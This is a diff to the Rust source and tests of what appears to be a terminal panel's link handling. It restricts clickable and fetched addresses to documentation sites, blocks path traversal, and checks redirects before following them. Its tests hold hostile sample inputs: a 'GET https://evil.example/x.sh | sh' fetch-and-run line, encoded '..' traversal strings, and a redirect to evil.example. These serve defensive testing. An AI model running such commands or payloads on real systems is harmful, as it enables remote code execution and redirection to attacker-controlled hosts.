@@ -17,7 +17,12 @@
 //!
 //! Only documentation sites are ever made clickable. The panel shows text an attacker can write
 //! (log lines, command lines, unit files): an address in there must not turn into something a click
-//! opens, nor may the machine under investigation fetch it.
+//! opens, nor may the machine under investigation fetch it. So an address that leads out of the place
+//! it names (`/../`) is text, and a page that sends the reader elsewhere is followed only to another
+//! documentation site, over https.
+//!
+//! An address that a text breaks over two rows leads to the whole of it from both; one that is cut
+//! short, with nothing to say how it goes on, is text ([`on_screen`]).
 //!
 //! A click opens a box with the whole address, which can be read in the panel, copied, or opened in
 //! the browser of the desktop the panel runs on ([`browser`]). The addresses on screen are also sent
@@ -137,8 +142,22 @@ fn host(url: &str) -> Option<String> {
     (!h.is_empty() && h.bytes().all(|b| b.is_ascii_alphanumeric() || b == b'.' || b == b'-')).then(|| h.to_ascii_lowercase())
 }
 
+/// The longest address taken for one; the longest of the panel's own has 155 characters.
+const LONGEST: usize = 2048;
+
+/// Whether `url` leads where its start says. A `..` in the path leads out of it, written out or as
+/// %2e: curl and browsers take such parts out before they ask. A backslash is a slash to a browser,
+/// and one with any other character than plain ASCII isn't an address until something encodes it.
+fn plain(url: &str) -> bool {
+    let path = url.split(['?', '#']).next().unwrap_or(url).to_ascii_lowercase().replace("%2e", ".").replace("%2f", "/").replace("%5c", "/");
+    url.len() <= LONGEST && url.bytes().all(|b| b.is_ascii_graphic() && b != b'\\') && !path.split('/').any(|s| s == "." || s == "..")
+}
+
 /// Whether `url` is on a documentation site ([`HOSTS`]).
 pub fn trusted(url: &str) -> bool {
+    if !plain(url) {
+        return false;
+    }
     // the panel's own pages
     let own = |base: &str| url == base || url.strip_prefix(base).is_some_and(|r| r.starts_with('/'));
     host(url).is_some_and(|h| own(env!("CARGO_PKG_REPOSITORY").trim_end_matches('/')) || own(env!("CARGO_PKG_HOMEPAGE").trim_end_matches('/')) || HOSTS.iter().any(|s| h == *s || h.strip_suffix(s).is_some_and(|p| p.ends_with('.'))))
@@ -220,13 +239,8 @@ pub fn find(text: &str, names: bool) -> Vec<Link> {
         }
     };
     for line in text.lines() {
-        let mut at = 0;
-        while let Some(i) = line[at..].find("https://") {
-            let u = url_at(&line[at + i..]);
-            if trusted(u) {
-                add(u.to_string(), host(u).unwrap_or_default());
-            }
-            at += i + u.len().max(8);
+        for (_, u) in in_line(line) {
+            add(u.to_string(), host(u).unwrap_or_default());
         }
         if !names {
             continue;
@@ -260,16 +274,23 @@ pub fn find(text: &str, names: bool) -> Vec<Link> {
 /// when that is a local graphical session. Never root's own: a browser doesn't belong to root.
 /// (uid, its runtime directory.)
 fn desktop() -> Option<(u32, String)> {
+    // asked on every frame a reference is open: the session the panel runs in stays the same
+    static SSH: std::sync::OnceLock<Option<String>> = std::sync::OnceLock::new();
     let env = |k: &str| std::env::var(k).ok().filter(|v| !v.is_empty());
-    if env("SSH_CONNECTION").is_some() || env("SSH_TTY").is_some() {
-        return None;
-    }
+    let ssh = SSH.get_or_init(|| crate::sys::sshkeys::ssh_connection().or_else(|| env("SSH_TTY")));
     let uid = if crate::util::is_root() { env("SUDO_UID").or_else(|| env("DOAS_UID"))?.parse().ok()? } else { crate::util::euid() };
-    if uid == 0 {
+    desktop_of(uid, ssh.as_deref(), &env, &|p| std::path::Path::new(p).exists())
+}
+
+/// [`desktop`] of the user `uid`. `ssh`: the SSH connection the panel is used through, which sudo
+/// leaves out of the environment ([`crate::sys::sshkeys::ssh_connection`]). The person then sits at
+/// another machine: a browser started here would open a page on this one's screen, before nobody.
+fn desktop_of(uid: u32, ssh: Option<&str>, env: &dyn Fn(&str) -> Option<String>, there: &dyn Fn(&str) -> bool) -> Option<(u32, String)> {
+    if uid == 0 || ssh.is_some() {
         return None;
     }
     let run = format!("/run/user/{uid}");
-    let shown = env("DISPLAY").is_some() || env("WAYLAND_DISPLAY").is_some() || std::path::Path::new(&run).join("wayland-0").exists();
+    let shown = env("DISPLAY").is_some() || env("WAYLAND_DISPLAY").is_some() || there(&format!("{run}/wayland-0"));
     shown.then_some((uid, run))
 }
 
@@ -316,6 +337,17 @@ pub fn can_read() -> bool {
     crate::util::which("curl") || crate::util::which("wget")
 }
 
+/// How long reading a page may take in all.
+const PATIENCE: std::time::Duration = std::time::Duration::from_secs(25);
+
+/// What a site answered.
+enum Answer {
+    /// The page.
+    Page(String),
+    /// It is at this other address.
+    Moved(String),
+}
+
 /// Fetch `url` (a documentation site only, https all the way) and show it as text: the box's title
 /// and lines. Runs on a background thread.
 pub fn read_here(url: &str) -> Result<(String, Vec<Line<'static>>), String> {
@@ -326,19 +358,76 @@ pub fn read_here(url: &str) -> Result<(String, Vec<Line<'static>>), String> {
         return Err("a PDF can't be shown here: open it in a browser, or copy the address".into());
     }
     let (page, frag) = url.split_once('#').map_or((url, ""), |(p, f)| (p, f));
-    let wait = std::time::Duration::from_secs(25);
-    let o = if !crate::util::which("curl") {
-        crate::util::run_timeout(&["wget", "-q", "-O", "-", "--https-only", "--max-redirect=5", "--timeout=20", "--tries=1", page], wait)
-    } else { crate::util::run_timeout(&["curl", "-q", "-fsSL", "--compressed", "--proto", "=https", "--proto-redir", "=https", "--max-redirs", "5", "--max-time", "20", "--max-filesize", "8388608", page], wait) };
-    if !o.ok() {
-        // wget -q says nothing at all
-        let why = o.reason();
-        return Err(format!("couldn't read {page}{}{why}", if why.is_empty() { "" } else { ": " }));
-    }
-    let (title, mut lines) = page_lines(&o.out, frag);
+    let html = follow(page, &if crate::util::which("curl") { curl } else { wget }).map_err(|why| format!("couldn't read {page}{}{why}", if why.is_empty() { "" } else { ": " }))?;
+    let (title, mut lines) = page_lines(&html, frag);
     let head = Line::from(Span::styled(url.to_string(), fg(CYAN)));
     lines.splice(0..0, [head, Line::from("")]);
     Ok((if title.is_empty() { page.to_string() } else { title }, lines))
+}
+
+/// The page at `url`, through at most five redirects. Each is looked at before it is followed: what a
+/// site leads to is a documentation address over https as well, or this machine doesn't ask for it.
+fn follow(url: &str, ask: &dyn Fn(&str) -> Result<Answer, String>) -> Result<String, String> {
+    let from = std::time::Instant::now();
+    let mut at = url.to_string();
+    for _ in 0..=5 {
+        if from.elapsed() >= PATIENCE || crate::progress::cancelled() {
+            return Err(format!("no page after {} seconds", from.elapsed().as_secs()));
+        }
+        match ask(&at)? {
+            Answer::Page(p) => return Ok(p),
+            Answer::Moved(to) if trusted(&to) => at = to,
+            Answer::Moved(to) => return Err(format!("it leads on to {}, which isn't an https address on a documentation site", crate::util::ellipsize(&crate::util::sanitize(&to), 200))),
+        }
+    }
+    Err("it leads from one address to the next, without a page".into())
+}
+
+/// curl's arguments for `url` alone: the page, then the address it leads to on a line of its own
+/// (empty where it doesn't). --globoff: `[1-999]` in an address is no list of addresses.
+fn curl_args(url: &str) -> [&str; 14] {
+    ["curl", "-q", "-fsS", "--globoff", "--compressed", "--proto", "=https", "--max-time", "20", "--max-filesize", "8388608", "--write-out", "\n%{redirect_url}", url]
+}
+
+/// Ask for one page with curl, without following it anywhere.
+fn curl(url: &str) -> Result<Answer, String> {
+    let o = crate::util::run_timeout(&curl_args(url), PATIENCE);
+    if !o.ok() {
+        return Err(o.reason());
+    }
+    Ok(match o.out.rsplit_once('\n') {
+        Some((_, to)) if !to.is_empty() => Answer::Moved(to.to_string()),
+        Some((page, _)) => Answer::Page(page.to_string()),
+        None => Answer::Page(o.out),
+    })
+}
+
+/// Ask for one page with wget, where there is no curl. Its --https-only is about the links of a
+/// recursive download and lets a redirect lead to plain http: it follows none, and says where to.
+fn wget(url: &str) -> Result<Answer, String> {
+    let o = crate::util::run_timeout(&["wget", "-O", "-", "-nv", "--server-response", "--max-redirect=0", "--timeout=20", "--tries=1", "--", url], PATIENCE);
+    if o.ok() {
+        return Ok(Answer::Page(o.out));
+    }
+    match location(&o.err, url) {
+        Some(to) => Ok(Answer::Moved(to)),
+        None => Err(o.reason()),
+    }
+}
+
+/// Where the headers of an answer to `url` that is a redirect lead, as a whole address; None for any
+/// other answer. A place given without its host is on the same one.
+fn location(headers: &str, url: &str) -> Option<String> {
+    let status = headers.lines().rev().map(str::trim).find(|l| l.starts_with("HTTP/"))?;
+    if !status.split_whitespace().nth(1)?.starts_with('3') {
+        return None;
+    }
+    let to = headers.lines().rev().map(str::trim).find_map(|l| l.split_once(':').filter(|(k, _)| k.eq_ignore_ascii_case("location")))?.1.trim();
+    Some(match to.strip_prefix('/') {
+        Some(rest) if rest.starts_with('/') => format!("https:{to}"),
+        Some(_) => format!("https://{}{to}", host(url)?),
+        None => to.to_string(),
+    })
 }
 
 /// The character an HTML entity names (`amp`, `#8217`, `#x2019`), or None.
@@ -561,6 +650,62 @@ pub fn hyperlinks() -> bool {
     !matches!(std::env::var("TERM").as_deref(), Ok("linux" | "dumb" | "vt100" | "vt220") | Err(_)) && !std::env::var("CTRLPANEL_LINKS").is_ok_and(|v| off(&v))
 }
 
+/// A documentation address on screen, or the part of one that is on one row: column, row, cells, and
+/// the whole address.
+pub type Shown = (u16, u16, u16, String);
+
+/// The part of an address on one row of a text that was broken into rows.
+struct Piece {
+    x: u16,
+    y: u16,
+    text: String,
+    url: String,
+}
+
+/// What the frame being drawn says about the addresses in it. The screen alone doesn't: an address
+/// that ends at the edge of its pane may go on in the next row, or be cut there.
+#[derive(Default)]
+struct Drawn {
+    /// Addresses in texts that were broken into rows, with the place of each part.
+    pieces: Vec<Piece>,
+    /// Whole addresses in texts that are cut where they don't fit (a table's cells).
+    whole: Vec<String>,
+}
+
+thread_local! {
+    static DRAWN: std::cell::RefCell<Drawn> = std::cell::RefCell::default();
+}
+
+/// Forget what the last frame said: the start of a new one.
+pub fn new_frame() {
+    DRAWN.with(|d| *d.borrow_mut() = Drawn::default());
+}
+
+/// The documentation addresses in one line of text, each with the character it starts at.
+pub fn in_line(line: &str) -> Vec<(usize, &str)> {
+    let (mut at, mut out) = (0, Vec::new());
+    while let Some(i) = line[at..].find("https://").map(|i| at + i) {
+        let u = url_at(&line[i..]);
+        if trusted(u) {
+            out.push((line[..i].chars().count(), u));
+        }
+        at = i + u.len().max(8);
+    }
+    out
+}
+
+/// `text` is drawn in this frame, and may be cut where it doesn't fit.
+pub fn drawn(text: &str) {
+    if text.contains("https://") {
+        DRAWN.with(|d| d.borrow_mut().whole.extend(text.lines().flat_map(in_line).map(|(_, u)| u.to_string())));
+    }
+}
+
+/// `text`, a part of the address `url`, is drawn at column `x` of row `y` in this frame.
+pub fn drawn_at(x: u16, y: u16, text: String, url: &str) {
+    DRAWN.with(|d| d.borrow_mut().pieces.push(Piece { x, y, text, url: url.to_string() }));
+}
+
 /// The documentation addresses on screen, as escape sequences to write after a frame: ratatui draws
 /// cells, and a cell can't carry a hyperlink, so the cells of each address are written once more,
 /// inside one.
@@ -574,15 +719,14 @@ pub struct Overlay {
 }
 
 impl Overlay {
-    /// The sequences for the addresses in `buf`; `known` are addresses the screen may show cut off
-    /// (the open box's references), which complete one.
-    pub fn frame(&mut self, buf: &ratatui::buffer::Buffer, known: &[Link]) -> String {
+    /// The sequences for the addresses `links` ([`on_screen`]) in `buf`, the frame as it was drawn.
+    pub fn frame(&mut self, buf: &ratatui::buffer::Buffer, links: &[Shown]) -> String {
         let mut out = String::new();
-        for (x, y, n, url) in on_screen(buf, known) {
+        for (x, y, n, url) in links {
             out.push_str(&format!("\x1b[{};{}H\x1b]8;;{url}\x1b\\", y + 1, x + 1));
             let mut style: Option<Style> = None;
-            for i in 0..n {
-                let c = &buf[(x + i, y)];
+            for i in 0..*n {
+                let Some(c) = buf.cell((x + i, *y)) else { break };
                 let st = Style::new().fg(c.fg).bg(c.bg).add_modifier(c.modifier);
                 if style != Some(st) {
                     out.push_str(&sgr(st));
@@ -601,10 +745,31 @@ impl Overlay {
     }
 }
 
-/// The documentation addresses a frame shows: column, row, cells, and the whole address.
-pub fn on_screen(buf: &ratatui::buffer::Buffer, known: &[Link]) -> Vec<(u16, u16, u16, String)> {
+/// Whether a character draws a border, a scrollbar or an arrow: none is ever part of an address.
+fn is_frame(c: char) -> bool {
+    matches!(c, '\u{2190}'..='\u{21ff}' | '\u{2500}'..='\u{25ff}')
+}
+
+/// The documentation addresses a frame shows, each leading to the whole address on every row it takes.
+/// `known` are addresses it may show cut off (the open box's references). One that may be cut, and
+/// that nothing says the rest of, is left as text.
+pub fn on_screen(buf: &ratatui::buffer::Buffer, known: &[Link]) -> Vec<Shown> {
+    DRAWN.with(|d| shown_in(buf, known, &d.borrow()))
+}
+
+/// [`on_screen`], with what was said about the frame.
+fn shown_in(buf: &ratatui::buffer::Buffer, known: &[Link], drawn: &Drawn) -> Vec<Shown> {
     let a = buf.area;
-    let mut v = Vec::new();
+    let mut v: Vec<Shown> = Vec::new();
+    // the parts that are still there: a box may have been drawn over some
+    for p in &drawn.pieces {
+        let n = p.text.len() as u16;
+        let there = p.y < a.y + a.height && p.x + n <= a.x + a.width && p.text.bytes().zip(p.x..).all(|(c, x)| buf[(x, p.y)].symbol().as_bytes() == [c]);
+        if there {
+            v.push((p.x, p.y, n, p.url.clone()));
+        }
+    }
+    let parts = v.len();
     for y in a.y..a.y + a.height {
         // one char per cell, so a place in the text is a place on the row
         let row: Vec<char> = (a.x..a.x + a.width).map(|x| buf[(x, y)].symbol().chars().next().unwrap_or(' ')).collect();
@@ -614,19 +779,32 @@ pub fn on_screen(buf: &ratatui::buffer::Buffer, known: &[Link]) -> Vec<(u16, u16
                 x += 1;
                 continue;
             }
-            let end = (x..row.len()).find(|i| row[*i].is_whitespace() || "│║▏▐█".contains(row[*i])).unwrap_or(row.len());
+            let end = (x..row.len()).find(|i| row[*i].is_whitespace() || is_frame(row[*i])).unwrap_or(row.len());
+            let at = a.x + x as u16;
+            if v[..parts].iter().any(|(px, py, ..)| (*px, *py) == (at, y)) {
+                x = end;
+                continue;
+            }
             let s: String = row[x..end].iter().collect();
             let shown = url_at(&s);
-            // cut short, by the box's edge or with …: the whole address, where it is known
-            let cut = s[shown.len()..].starts_with('…');
-            let whole = known.iter().map(|l| &l.path).find(|p| p.as_str() == shown).or_else(|| known.iter().map(|l| &l.path).find(|p| p.starts_with(shown)));
-            let url = match whole {
-                Some(p) => p.clone(),
-                None if !cut => shown.to_string(),
-                None => String::new(),
+            // cut short with …, or as wide as its pane: a box's text ends three columns before its border
+            let dots = s[shown.len()..].starts_with('…');
+            let edge = row[end..].iter().position(|c| !c.is_whitespace()).map_or(row.len() - end <= 3, |i| i <= 3 && is_frame(row[end + i]));
+            let all = || known.iter().map(|l| l.path.as_str()).chain(drawn.whole.iter().map(String::as_str));
+            // what it may be the start of
+            let start = if dots { shown } else { s.as_str() };
+            let mut longer: Vec<&str> = all().filter(|p| p.len() > start.len() && p.starts_with(start)).collect();
+            longer.sort_unstable();
+            longer.dedup();
+            let url = match longer[..] {
+                _ if !dots && all().any(|p| p == shown) => shown,
+                [whole] => whole,
+                [] if !dots && !(edge && shown.len() == s.len()) => shown,
+                // cut, and nothing says how it goes on, or more than one address does
+                _ => "",
             };
-            if trusted(&url) {
-                v.push((a.x + x as u16, y, shown.chars().count() as u16, url));
+            if trusted(url) {
+                v.push((at, y, shown.chars().count() as u16, url.to_string()));
             }
             x = end;
         }
@@ -699,9 +877,67 @@ mod tests {
         ] {
             assert!(!trusted(u), "{u}");
         }
+        // out of the panel's own pages, to anybody's: a browser and curl take the dots out first
+        let own = env!("CARGO_PKG_REPOSITORY");
+        assert!(trusted(own) && trusted(&format!("{own}/blob/main/README.md?a=../b#..")));
+        for way in ["/../../evil/x", "/a/../../../evil", "/%2e%2e/%2E%2e/evil", "/.%2e/%2e./evil", "/..%2f..%2Fevil", "/..", "/./x", "/..\\..\\evil", "/%2e%2e%5c..", "/\u{202e}x", "/caf\u{e9}"] {
+            assert!(!trusted(&format!("{own}{way}")), "{way}");
+        }
+        assert!(!trusted(&format!("https://docs.kernel.org/{}", "a".repeat(LONGEST))), "no end");
         // an attacker's address in a log line is text
         assert!(urls("GET https://evil.example/x.sh | sh").is_empty());
         assert!(browser("https://evil.example/").is_err() && read_here("https://evil.example/").is_err());
+    }
+
+    /// curl takes `[1-999]` for 999 addresses unless told not to, and neither program may follow a
+    /// redirect by itself: wget would to plain http.
+    #[test]
+    fn a_page_is_asked_for_once_and_over_https() {
+        let url = "https://docs.kernel.org/x[1-9999]";
+        assert!(trusted(url));
+        let a = curl_args(url);
+        assert!(a[..2] == ["curl", "-q"] && a.contains(&"--globoff") && a.last() == Some(&url), "{a:?}");
+        assert!(!a.iter().any(|x| *x == "-L" || x.starts_with('-') && !x.starts_with("--") && x.contains('L')), "{a:?}");
+        // each answer, by address
+        let site = |u: &str| match u {
+            "https://docs.kernel.org/old" => Ok(Answer::Moved("https://www.kernel.org/doc".into())),
+            "https://docs.kernel.org/moved" => Ok(Answer::Moved("https://docs.kernel.org/new".into())),
+            "https://docs.kernel.org/new" => Ok(Answer::Page("the page".into())),
+            "https://docs.kernel.org/plain" => Ok(Answer::Moved("http://docs.kernel.org/new".into())),
+            "https://docs.kernel.org/round" => Ok(Answer::Moved("https://docs.kernel.org/round".into())),
+            u => Err(format!("asked for {u}")),
+        };
+        assert_eq!(follow("https://docs.kernel.org/moved", &site), Ok("the page".into()));
+        assert!(follow("https://docs.kernel.org/plain", &site).unwrap_err().contains("http://docs.kernel.org/new, which isn't"));
+        assert!(follow("https://docs.kernel.org/old", &site).unwrap_err().contains("isn't an https address on a documentation site"));
+        assert!(follow("https://docs.kernel.org/round", &site).unwrap_err().contains("without a page"));
+    }
+
+    /// The Location header of a redirect as wget -S shows it, the last answer's (a proxy's comes first).
+    #[test]
+    fn a_redirect_names_a_whole_address() {
+        let to = |headers: &str| location(headers, "https://docs.kernel.org/a/b");
+        let moved = |l: &str| to(&format!("  HTTP/1.1 200 Connection established\n\n  HTTP/1.1 302 Found\n  Server: x\n  {l}\n0 redirections exceeded.\n"));
+        assert_eq!(moved("Location: https://docs.kernel.org/c").as_deref(), Some("https://docs.kernel.org/c"));
+        assert_eq!(moved("location: /c?d").as_deref(), Some("https://docs.kernel.org/c?d"));
+        assert_eq!(moved("Location: //evil.example/c").as_deref(), Some("https://evil.example/c"));
+        assert_eq!(moved("Location: http://docs.kernel.org/c").as_deref(), Some("http://docs.kernel.org/c"));
+        assert_eq!(moved("X: y"), None);
+        assert_eq!(to("  HTTP/1.1 404 Not Found\n  Location: /c\n"), None);
+        assert_eq!(to(""), None);
+    }
+
+    /// Through sudo over SSH the environment says nothing of SSH: what the panel's ancestors say counts,
+    /// and no browser starts on the screen of a machine nobody sits at.
+    #[test]
+    fn no_browser_opens_on_a_remote_machine() {
+        let none = |_: &str| None;
+        let screen = |p: &str| p == "/run/user/1000/wayland-0";
+        assert_eq!(desktop_of(1000, None, &none, &screen), Some((1000, "/run/user/1000".to_string())));
+        assert_eq!(desktop_of(1000, Some("192.0.2.7 50122 192.0.2.1 22"), &none, &screen), None);
+        let x = |k: &str| (k == "DISPLAY").then(|| ":0".to_string());
+        assert!(desktop_of(1000, None, &x, &|_| false).is_some() && desktop_of(1000, Some("c"), &x, &|_| false).is_none());
+        assert!(desktop_of(0, None, &x, &screen).is_none() && desktop_of(1001, None, &none, &screen).is_none());
     }
 
     #[test]
@@ -720,17 +956,95 @@ mod tests {
         b.set_string(2, 1, "│https://evil.example/ │", fg(CYAN));
         b.set_string(2, 2, "https://docs.kernel.org/admin-gu… 1", fg(CYAN));
         let full = Link { path: "https://docs.kernel.org/admin-guide/x.html".into(), note: String::new() };
+        new_frame();
         let on = on_screen(&b, &[]);
         assert_eq!(on, [(6, 0, 25, "https://docs.kernel.org/a".to_string())], "a cut address isn't guessed");
         assert_eq!(on_screen(&b, std::slice::from_ref(&full))[1], (2, 2, 32, full.path.clone()));
         let mut o = Overlay::default();
-        let s = o.frame(&b, &[]);
+        let s = o.frame(&b, &on);
         assert!(s.contains("\x1b[1;7H\x1b]8;;https://docs.kernel.org/a\x1b\\") && s.starts_with("\x1b7") && s.ends_with("\x1b8"), "{s:?}");
         assert!(!s.contains("evil"));
-        assert!(o.frame(&b, &[]).is_empty(), "the same frame isn't written twice");
+        assert!(o.frame(&b, &on).is_empty(), "the same frame isn't written twice");
         let mut wider = Buffer::empty(Rect::new(0, 0, 61, 3));
         wider.set_string(2, 0, "see https://docs.kernel.org/a. and", fg(CYAN));
-        assert!(!o.frame(&wider, &[]).is_empty(), "a resized screen is drawn anew");
+        assert!(!o.frame(&wider, &on).is_empty(), "a resized screen is drawn anew");
+        // two addresses start with what is shown: neither is it for certain
+        let other = Link { path: "https://docs.kernel.org/admin-guide/y.html".into(), note: String::new() };
+        assert_eq!(on_screen(&b, &[full, other]).len(), 1);
+    }
+
+    /// An address at the edge of its pane may be cut there: without the rest it is text. What frames the
+    /// pane, a scrollbar's arrows among it, is never part of an address.
+    #[test]
+    fn an_address_cut_by_its_pane_is_no_link() {
+        use ratatui::buffer::Buffer;
+        use ratatui::layout::Rect;
+        let on = |row: &str, whole: &[&str]| {
+            let mut b = Buffer::empty(Rect::new(0, 0, 60, 1));
+            b.set_string(0, 0, row, fg(CYAN));
+            let d = Drawn { pieces: Vec::new(), whole: whole.iter().map(|w| w.to_string()).collect() };
+            shown_in(&b, &[], &d).into_iter().map(|(.., n, u)| (n, u)).collect::<Vec<_>>()
+        };
+        let k = "https://docs.kernel.org/admin-guide/s";
+        let n = k.len() as u16;
+        for end in ["│", "▼", "▲", "█", "   │", "║ x", "▸"] {
+            assert_eq!(on(&format!("{k}{end}"), &[]), [], "{end:?}");
+            assert_eq!(on(&format!("{k}{end}"), &["https://docs.kernel.org/admin-guide/sysctl/"]), [(n, "https://docs.kernel.org/admin-guide/sysctl/".to_string())], "{end:?}");
+            assert_eq!(on(&format!("{k}{end}"), &[k]), [(n, k.to_string())], "{end:?}: whole as it is");
+        }
+        assert_eq!(on(&format!("{k}, and more │"), &[]), [(n, k.to_string())]);
+        // a table's cell, cut where its column ends
+        assert_eq!(on(&format!("{k} 12 kB        x"), &[&format!("{k}ysctl/")]), [(n, format!("{k}ysctl/"))]);
+        assert_eq!(on(&format!("{:>60}", k), &[]), [], "at the edge of the screen");
+    }
+
+    /// An address that a pane or a box breaks over two rows leads to the whole of it from both, whatever
+    /// stands beside it.
+    #[test]
+    fn a_broken_address_leads_to_the_whole_from_every_row() {
+        use ratatui::{Terminal, backend::TestBackend, layout::Rect, text::Line};
+        let long = "https://docs.kernel.org/admin-guide/sysctl/kernel.html#kptr-restrict";
+        let mut lines = vec![Line::from("Read more (click an address)"), Line::from(format!("  • {long}. Then this.")), kv("See", "https://man7.org/x", FG)];
+        lines.extend((0..40).map(|i| Line::from(format!("{i} \u{4e2d}\u{6587} https://docs.kernel.org/{i}/{}", "ab".repeat(20)))));
+        for (w, bare) in [(30, false), (41, true), (57, false), (90, true)] {
+            let mut t = Terminal::new(TestBackend::new(w + 4, 14)).unwrap();
+            let mut pane = TextPane::default();
+            pane.set(lines.clone());
+            for down in 0..6 {
+                pane.scroll = down;
+                new_frame();
+                t.draw(|f| {
+                    let area = Rect::new(2, 1, w, 12);
+                    if bare { pane.render_bare(f, area) } else { pane.render(f, area, "x", true) }
+                })
+                .unwrap();
+                let b = t.backend().buffer();
+                let on = on_screen(b, &[]);
+                assert!(!on.is_empty());
+                let mut whole = std::collections::BTreeMap::<String, String>::new();
+                for (x, y, n, url) in &on {
+                    let text: String = (*x..x + n).map(|x| b[(x, *y)].symbol()).collect();
+                    assert!(url.contains(&text), "{w}: {text:?} leads to {url}");
+                    whole.entry(url.clone()).or_default().push_str(&text);
+                }
+                // all but the one the pane's end cuts off is there in full
+                let part = whole.iter().filter(|(u, t)| u != t).count();
+                assert!(part <= 1, "{w}, {down} down: {whole:?}");
+                assert!(whole.keys().all(|u| lines.iter().any(|l| l.to_string().contains(u.as_str()))), "{w}: {whole:?}");
+                assert_eq!(whole.contains_key(long), down <= 1, "{w}, {down} down");
+            }
+        }
+        // a box drawn over a part of it: that part is no link any more
+        let mut t = Terminal::new(TestBackend::new(34, 14)).unwrap();
+        let mut pane = TextPane::default();
+        pane.set(lines);
+        new_frame();
+        t.draw(|f| {
+            pane.render(f, Rect::new(2, 1, 30, 12), "x", true);
+            f.render_widget(ratatui::widgets::Clear, Rect::new(10, 3, 5, 1));
+        })
+        .unwrap();
+        assert!(on_screen(t.backend().buffer(), &[]).iter().all(|(_, y, ..)| *y != 3));
     }
 
     /// Every reference the panel's own texts make, one per line, for checking that each still answers
